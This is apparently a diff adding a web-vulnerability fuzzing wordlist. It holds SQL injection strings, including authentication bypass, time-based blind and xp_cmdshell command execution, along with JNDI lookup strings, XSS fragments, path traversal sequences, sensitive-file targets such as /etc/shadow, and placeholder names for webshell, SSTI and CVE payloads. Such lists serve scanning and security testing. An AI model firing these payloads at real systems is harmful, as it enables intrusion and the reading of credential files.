@@ -1,0 +1,93 @@
+' OR '1'='1
+' OR 1=1--
+' AND 1=1--
+' AND 1=2--
+1' AND '1'='1
+1' AND '1'='2
+' UNION SELECT NULL--
+' UNION SELECT 1,2,3,4,5--
+' UNION SELECT @@version,2,3,4,5--
+' WAITFOR DELAY '0:0:5'--
+1' OR SLEEP(5)--
+'; WAITFOR DELAY '0:0:5'--
+1' OR pg_sleep(5)--
+' OR BENCHMARK(5000000,MD5(1))--
+admin'--
+' OR '1'='1' /
+%27 OR 1=1--
+%2527 OR 1=1--
+'; EXEC xp_cmdshell('dir')--
+'/**/OR/**/1=1--
+[PERL] $jndi:ldap://test
+[PERL] $jndi:rmi://test
+[PERL] $jndi:dns://test
+XSS_SCRIPT
+XSS_IMG_ALERT
+XSS_SVG_ALERT
+'><script>
+"><script>
+javascript:
+onerror=
+onload=
+onfocus=
+onmouseover=
+onclick=
+../../
+..\..\
+%2e%2e%2f
+%252e%252e%252f
+....//
+..%252f
+..%c0%ae%c0%ae%c0%af
+..;\
+boot.ini
+win.ini
+/etc/passwd
+/etc/shadow
+/etc/hosts
+/proc/self/environ
+/proc/self/fd/0
+SSTI_7x7
+SSTI_CONFIG
+SSTI_SELF
+LFI_TRAVERSAL
+PHP_WRAPPER
+JNDI_LDAP
+CRLF_INJECTION
+OPEN_REDIRECT
+SQLI_UNION_COLS
+SQLI_ERROR_BASED
+BLIND_SQLI
+TIME_SQLI
+AUTH_BYPASS
+COMMAND_INJECTION
+FILE_UPLOAD
+XXE_INJECTION
+SSTI_JINJA
+SSTI_TWIG
+SSTI_FREEMARKER
+SSTI_VELOCITY
+SSTI_JADE
+SSTI_MUSTACHE
+SSTI_MARKO
+SSTI_NUNJUCKS
+SSTI_PUG
+SSTI_HANDLEBARS
+SSTI_DOT
+SSTI_RAZOR
+SSTI_BLUE
+SSTI_SMART
+SSTI_MVEL
+SSTI_EL
+SSTI_SPEL
+SSTI_OGNL
+NO_BREAK_SPACE
+UTF8_BOM
+HALF_WIDTH
+FULL_WIDTH
+BACKDOOR_PHP
+WEBSHELL_ASP
+WEBSHELL_JSP
+CVE_2021_44228
+CVE_2017_5638
+CVE_2017_9841
